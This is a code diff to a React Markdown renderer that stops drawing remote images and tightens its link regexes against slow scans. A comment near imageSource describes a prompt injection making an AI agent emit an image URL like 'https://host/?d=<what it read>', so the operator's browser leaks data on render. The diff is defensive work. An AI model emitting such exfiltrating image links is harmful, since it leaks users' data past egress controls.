@@ -1,6 +1,6 @@
 "use client";
 
-import { useId, type ReactNode } from "react";
+import { useId, useSyncExternalStore, type ReactNode } from "react";
 import { Disclosure } from "./ui/Disclosure";
 import { Table, TableWrap, TBody, Td, Th, THead, Tr } from "./ui/Table";
 
@@ -27,9 +27,11 @@ import { Table, TableWrap, TBody, Td, Th, THead, Tr } from "./ui/Table";
  * layout engine; a ```mermaid fence needs a diagram renderer (it renders as the
  * code it is, which is honest); `![[note]]` transclusion needs a second fetch
  * and a recursion guard; and a vault-relative image needs a file-serving route
- * with the containment `resolveInMount` does for a folder — so an `![](…)` is
- * drawn only where the URL is one a browser can already fetch, and is its alt
- * text otherwise. Raw HTML stays refused; see below.
+ * with the containment `resolveInMount` does for a folder — so a relative
+ * `![](…)` is its alt text. So is a remote one, with a link beside it: drawing
+ * it would be a request to wherever the text pointed, made with no click, and
+ * `imageSource` says which images are drawn at all. Raw HTML stays refused; see
+ * below.
  *
  * A dependency was considered and not added. This is string handling that emits
  * React nodes, so there is no `dangerouslySetInnerHTML` and no sanitiser to
@@ -408,6 +410,16 @@ export function blocksOf(text: string): Block[] {
  *
  * A tag refuses a preceding word character for the same reason (`C#` is a
  * language) and requires a letter somewhere (`#42` is an issue number).
+ *
+ * No bracketed body may contain a `[`, and that is what keeps a line linear.
+ * The scan tries every alternative at every `[`, so a body that could cross
+ * the next `[` rescanned the rest of the line from each one: 60 KB of `[` with
+ * no `]` took 1.4 s to render, and a stuck tab is what a model's runaway line
+ * costs the operator. Stopping at the next `[` means each character is read
+ * from one opener at most. It is also CommonMark's answer to `[a [b](url)` —
+ * the link is `b`, the innermost bracket, where this used to make it `a [b` —
+ * and no link stops rendering: link text holding a balanced `[x]` never was
+ * one, since its body stopped at the first `]` either way.
  */
 const INLINE = new RegExp(
   [
@@ -416,9 +428,9 @@ const INLINE = new RegExp(
     /`[^`\n]+`/,
     /%%[^\n]*?%%/,
     /!?\[\[[^\][\n]+\]\]/,
-    /!\[[^\]\n]*\]\([^\s()]*\)/,
-    /\[\^[^\]\s]+\]/,
-    /\[[^\]\n]+\]\([^\s()]*\)/,
+    /!\[[^\][\n]*\]\([^\s()]*\)/,
+    /\[\^[^\][\s]+\]/,
+    /\[[^\][\n]+\]\([^\s()]*\)/,
     /\*\*\*[^\s*][^*\n]*\*\*\*/,
     /\*\*[^\s*][^*\n]*\*\*/,
     /\*[^\s*][^*\n]*\*/,
@@ -434,7 +446,7 @@ const INLINE = new RegExp(
   "g",
 );
 
-const MD_LINK = /^!?\[([^\]\n]*)\]\(([^\s()]*)\)$/;
+const MD_LINK = /^!?\[([^\][\n]*)\]\(([^\s()]*)\)$/;
 const WIKILINK = /^!?\[\[([^\][\n]+)\]\]$/;
 
 /** A `[[Target#Heading|label]]`, taken apart. */
@@ -506,6 +518,12 @@ type Ctx = {
    * time would narrow the text by the box's own padding for no reason.
    */
   measure: string;
+  /**
+   * The page's own origin, or `null` where there is no page: on the server and
+   * in a test. On the context because `imageSource` needs it and `inline` is a
+   * function rather than a component, so it cannot ask for it itself.
+   */
+  origin: string | null;
 };
 
 /** Class strings joined, skipping the empty ones — `measure` is often empty. */
@@ -556,6 +574,39 @@ function safeHref(url: string): string | null {
 }
 
 /**
+ * Which `![](…)` is drawn, and from where: a `data:image/` URI, or a URL on the
+ * page's own origin. Exported for the test.
+ *
+ * An `<img>` is fetched the moment it is drawn, with no click, from wherever
+ * the text pointed — and the text is a model's. A chat turn is written by a
+ * child whose job is reading untrusted issues, pull requests and files, so a
+ * prompt injection that gets `![](https://host/?d=<what it read>)` into a turn
+ * has the operator's browser deliver that query string as soon as the poll
+ * draws the partial text, from outside every egress limit the container has.
+ * A `data:` URI fetches nothing and the page's own origin is this app, so
+ * those two are drawn; anything else is a link the reader can choose to follow
+ * (see `image`). `img-src 'self' data:` in `next.config.ts` is the same rule
+ * enforced by the browser, for a renderer that forgets this one.
+ *
+ * Relative URLs are refused with everything else rather than counted as
+ * same-origin: in a note they are vault-relative, so they would resolve
+ * against this app's routes and fetch the wrong thing — see the module doc.
+ */
+export function imageSource(url: string, origin: string | null): string | null {
+  const src = url.trim();
+  if (/^data:image\//i.test(src)) return src;
+  if (origin === null || safeHref(src) === null) return null;
+  let parsed: URL;
+  try {
+    parsed = new URL(src);
+  } catch {
+    // An absolute URL the browser cannot parse is not one it would load.
+    return null;
+  }
+  return parsed.origin === origin ? src : null;
+}
+
+/**
  * Trailing sentence punctuation is not part of a bare URL. The characters cut
  * here are not dropped — `inline` rewinds its cursor, so they are emitted by
  * the next run of plain text.
@@ -589,6 +640,37 @@ function link(href: string, label: string, key: string): ReactNode {
     <a key={key} href={href} target="_blank" rel="noreferrer noopener" className={LINK_CLASS}>
       {label}
     </a>
+  );
+}
+
+/**
+ * An `![alt](url)`: drawn where `imageSource` allows it, and otherwise the alt
+ * text — which is what the author wrote the image to say — followed by the URL
+ * as a link, labelled with the whole URL because what the reader is deciding
+ * is whether to send a request to it. A URL `safeHref` refuses is the alt text
+ * alone, as it always was.
+ */
+function image(alt: string, url: string, key: string, ctx: Ctx): ReactNode {
+  const src = imageSource(url, ctx.origin);
+  if (src) {
+    return (
+      <img
+        key={key}
+        src={src}
+        alt={alt}
+        loading="lazy"
+        referrerPolicy="no-referrer"
+        className="my-2 max-w-full rounded-sm border border-line"
+      />
+    );
+  }
+  const href = safeHref(url);
+  if (!href) return alt;
+  return (
+    <span key={key}>
+      {alt && `${alt} `}
+      {link(href, href, `${key}:a`)}
+    </span>
   );
 }
 
@@ -703,23 +785,7 @@ function inline(text: string, key: string, ctx: Ctx): ReactNode[] {
     }
     if (token.startsWith("![")) {
       const md = MD_LINK.exec(token);
-      const src = md ? safeHref(md[2]) : null;
-      // No src a browser can fetch means the alt text, which is what the author
-      // wrote the image to say.
-      out.push(
-        md && src ? (
-          <img
-            key={id}
-            src={src}
-            alt={md[1]}
-            loading="lazy"
-            referrerPolicy="no-referrer"
-            className="my-2 max-w-full rounded-sm border border-line"
-          />
-        ) : (
-          (md?.[1] ?? token)
-        ),
-      );
+      out.push(md ? image(md[1], md[2], id, ctx) : token);
       continue;
     }
     if (token.startsWith("[^")) {
@@ -857,16 +923,16 @@ const MEASURE = "max-w-[68ch]";
  * the third thing the measure does not cap: a diagram squeezed to the width of
  * the prose is a diagram nobody can read.
  *
- * `MD_LINK` and `safeHref` rather than a second pattern, so this answers the
- * same question `inline` does a few lines later — an `![](…)` whose URL no
- * browser will fetch is drawn as its alt text, which is prose and belongs at
- * the measure like any other.
+ * `MD_LINK` and `imageSource` rather than a second pattern, so this answers the
+ * same question `inline` does a few lines later — an `![](…)` this will not
+ * draw is its alt text and perhaps a link, which is prose and belongs at the
+ * measure like any other.
  */
-function isFigure(text: string): boolean {
+function isFigure(text: string, origin: string | null): boolean {
   const only = text.trim();
   if (!only.startsWith("!")) return false;
   const image = MD_LINK.exec(only);
-  return image !== null && safeHref(image[2]) !== null;
+  return image !== null && imageSource(image[2], origin) !== null;
 }
 
 /**
@@ -1223,7 +1289,7 @@ function leaf(block: Exclude<Block, ItemBlock>, key: string, ctx: Ctx): ReactNod
     );
   }
   return (
-    <p key={key} className={cls("my-2.5", isFigure(block.text) ? "" : ctx.measure)}>
+    <p key={key} className={cls("my-2.5", isFigure(block.text, ctx.origin) ? "" : ctx.measure)}>
       {inlineLines(block.text, key, ctx)}
     </p>
   );
@@ -1306,7 +1372,7 @@ function render(blocks: Block[], keyBase: string, ctx: Ctx): ReactNode[] {
       }
       const text = lines.join("\n");
       out.push(
-        <p key={key} className={cls("my-2.5", isFigure(text) ? "" : ctx.measure)}>
+        <p key={key} className={cls("my-2.5", isFigure(text, ctx.origin) ? "" : ctx.measure)}>
           {inlineLines(text, key, ctx)}
         </p>,
       );
@@ -1350,6 +1416,14 @@ function render(blocks: Block[], keyBase: string, ctx: Ctx): ReactNode[] {
   return out;
 }
 
+// A page's origin does not change while it is open, so there is nothing to
+// subscribe to. The server has no page and so no origin, which draws a
+// same-origin image as its link there; hydration then swaps the image in
+// without a mismatch, which reading `window` during render would not.
+const subscribeToNothing = () => () => {};
+const pageOrigin = () => window.location.origin;
+const noOrigin = () => null;
+
 export function Markdown({
   text,
   resolveWikilink,
@@ -1368,6 +1442,7 @@ export function Markdown({
   resolveWikilink?: (link: Wikilink) => WikilinkResolution;
 }) {
   const ids = useId().replace(/[^A-Za-z0-9]/g, "");
+  const origin = useSyncExternalStore(subscribeToNothing, pageOrigin, noOrigin);
   const blocks = blocksOf(text);
   // Numbered where they were defined, not where they were first cited: that is
   // what Obsidian draws, and a list whose numbers run 2, 1, 3 down the page
@@ -1405,6 +1480,7 @@ export function Markdown({
         // and a chat turn are a list of what happened and are scanned, and
         // narrowing those four surfaces is not what a measure is for.
         measure: resolveWikilink === undefined ? "" : MEASURE,
+        origin,
       })}
     </div>
   );
